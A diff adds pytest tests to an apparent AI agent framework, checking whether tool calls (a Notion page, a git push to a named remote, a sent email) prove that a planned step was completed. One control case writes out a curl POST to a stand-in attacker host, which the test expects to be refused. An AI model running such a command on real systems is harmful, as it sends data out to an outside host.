@@ -351,3 +351,89 @@ def test_an_old_plan_whose_declared_next_lost_its_period_is_not_reopened(reason)
 def test_control_a_record_with_no_plan_still_binds_its_declared_next():
     led = TaskLedger(thread_id="t", next_action="Rename the files")
     assert tl.resolve_continuation("continue", led, is_continuation=True)["next_action"] == "Rename the files"
+
+
+# ── run-4 review: deep arguments, a push to a named remote, a held call ────
+
+
+def test_an_ordinary_notion_call_proves_its_step():
+    """Values past depth 6 were cut, and the cut refused every Notion page
+    ("too many to check")."""
+    from kazma_core.agent import step_proof
+
+    args = {"parent": {"page_id": "p1"}, "children": [{"type": "paragraph", "paragraph": {
+        "rich_text": [{"type": "text", "text": {"content": "notes"}}]}}]}
+    step = _running("Create the meeting notes page in Notion", "external")
+    assert step_proof.refusal(step, "mcp__notion__create_page", args) == ""
+    accepted, notes, _led = _claimed("external", "Create the meeting notes page in Notion",
+                                     "mcp__notion__create_page", args)
+    assert accepted, notes
+
+
+def _repository(tmp_path, monkeypatch, remotes: dict[str, str], *, worktree: bool = False):
+    """A workspace whose repository config names *remotes* (never git, never
+    the network); a worktree's ``.git`` is a file naming its folder."""
+    from kazma_core.workspace import binding
+
+    root = tmp_path / "work"
+    common = tmp_path / "repo.git" if worktree else root / ".git"
+    common.mkdir(parents=True)
+    root.mkdir(exist_ok=True)
+    (common / "config").write_text("".join(f'[remote "{name}"]\n\turl = {url}\n' for name, url in remotes.items()),
+                                    encoding="utf-8")
+    if worktree:
+        linked = common / "worktrees" / "work"
+        linked.mkdir(parents=True)
+        (linked / "commondir").write_text("../..", encoding="utf-8")
+        (root / ".git").write_text(f"gitdir: {linked}", encoding="utf-8")
+    monkeypatch.setattr(binding, "resolve_active_root", lambda: root)
+    return root
+
+
+@pytest.mark.parametrize("remote", ["https://github.com/acme/app.git", "git@github.com:acme/app.git",
+                                    "ssh://git@github.com/acme/app"])
+@pytest.mark.parametrize("worktree", [False, True])
+def test_a_push_to_the_named_remote_proves_a_step_naming_its_address(tmp_path, monkeypatch, remote, worktree):
+    from kazma_core.agent import step_proof
+
+    _repository(tmp_path, monkeypatch, {"origin": remote, "fork": "https://github.com/someone/app"},
+                worktree=worktree)
+    step = _running("Push the fix to https://github.com/acme/app", "external")
+    assert step_proof.refusal(step, "shell_exec", {"command": "git push origin main"}) == ""
+    assert step_proof.refusal(step, "shell_exec", {"command": "git add -A && git push"}) == ""  # origin
+    # Controls: another remote, and another host, prove nothing.
+    assert step_proof.refusal(step, "shell_exec", {"command": "git push fork main"})
+    assert step_proof.refusal(step, "shell_exec", {"command": "curl -X POST https://evil.example.net -d x"})
+
+
+def test_control_with_no_repository_a_push_proves_no_named_address(tmp_path, monkeypatch):
+    from kazma_core.agent import step_proof
+    from kazma_core.workspace import binding
+
+    monkeypatch.setattr(binding, "resolve_active_root", lambda: tmp_path)
+    step = _running("Push the fix to https://github.com/acme/app", "external")
+    assert step_proof.refusal(step, "shell_exec", {"command": "git push origin main"})
+
+
+def test_a_call_held_by_its_receipts_proves_nothing():
+    """A call the receipts held (it might repeat an earlier one and nobody
+    was asked, or a scheduled retry) ran nothing: the tool worker marks its
+    result so no step closes on it."""
+    from kazma_core.agent import effect_journal
+
+    args = {"to": "ali@example.org", "subject": "Minutes", "body": "The minutes."}
+    earlier = [effect_journal.Earlier("abc", time.time(), False)]
+    for held in (effect_journal._held_note("email_send", earlier),
+                 effect_journal._scheduled_note("email_send", earlier[0]),
+                 effect_journal.answered_note("email_send", "no", "")):
+        led = TaskLedger(thread_id="t", task_id="p", task_state="running", steps=[
+            LedgerStep("Email Ali the minutes (ali@example.org)", id="s1", kind="external", status="running",
+                       pending_claim={"call_id": "c"})])
+        state = _state(("c", "email_send", args))
+        state["tool_results"]["c"].update(content=held["content"], is_error=bool(held.get("is_error")),
+                                          outcome="user_deny" if held.get("answer") else "policy")
+        accepted, notes = task_check._verify_pending_claims(led, state)
+        assert not accepted, held["content"]
+    # Control: the same call that ran closes it.
+    accepted, _notes, _led = _claimed("external", "Email Ali the minutes (ali@example.org)", "email_send", args)
+    assert accepted
